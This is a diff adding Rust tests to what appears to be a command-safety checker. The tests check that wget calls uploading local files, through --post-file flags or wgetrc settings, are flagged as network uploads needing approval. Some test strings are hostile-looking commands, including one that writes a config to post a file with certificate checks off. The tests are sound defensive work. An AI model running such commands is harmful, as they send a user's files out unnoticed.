@@ -1528,6 +1528,49 @@ fn wget_uses_the_configured_directory_for_default_downloads() {
 }
 
 #[test]
+fn wget_binds_the_effective_post_file_as_a_request_input() {
+    for (command, source) in [
+        ("WGETRC=options wget https://example.test/data", Some("/workspace/my data")),
+        ("wget --config=options -O - --check-certificate https://example.test/data", Some("/workspace/my data")),
+        ("HOME=/home/test wget https://example.test/data", Some("/home/test/payload")),
+        ("WGETRC=options wget http://127.0.0.1/data", None),
+        ("WGETRC=options wget --post-file=other https://example.test/data", Some("/workspace/other")),
+        ("WGETRC=options wget --post-file other https://example.test/data", Some("/workspace/other")),
+        ("WGETRC=options wget --no-config https://example.test/data", None),
+        ("WGETRC=missing wget https://example.test/data", None),
+    ] {
+        let files = Files::default()
+            .file("/workspace/options", "post_file = other\nPostFile = my data\n")
+            .file("/workspace/my data", "first")
+            .file("/workspace/other", "second")
+            .file("/home/test/.wgetrc", "post_file = ~/payload\n")
+            .file("/home/test/payload", "third");
+        let result = check(command, files);
+        let input = result.decision_trace.evidence.iter().find_map(|e| match &e.kind {
+            EvidenceKind::NetworkUpload(upload) => upload.local_source.as_deref(),
+            _ => None,
+        });
+        assert_eq!(input, source, "{command}: {:?}", result.reasons);
+        let expected = if source.is_some() { Decision::NeedApproval } else { Decision::Allow };
+        assert_eq!(result.decision, expected, "{command}: {:?}", result.reasons);
+    }
+}
+
+#[test]
+fn wget_combines_post_file_with_independent_download_and_tls_settings() {
+    let result = check(
+        "printf 'post_file = data\\ndir_prefix = /external\\ncheck_certificate = off\\n' > options && WGETRC=options wget https://example.test/file",
+        Files::default().file("/external/present", "").file("/workspace/data", "content"),
+    );
+    assert!(parse(&result).complete);
+    assert!(tls_control(&result));
+    assert!(result.decision_trace.findings.iter().any(|f| f.rule_id == RuleId::NetworkUpload));
+    assert!(result.decision_trace.path_targets.iter().any(|p| {
+        p.operation == PathTargetOperation::Write && p.spelling.as_deref() == Some("/external/file")
+    }));
+}
+
+#[test]
 fn wget_applies_the_directory_from_an_earlier_write() {
     let result = check(
         "printf 'dir_prefix = /external\\n' > settings && WGETRC=settings wget https://example.test/file",
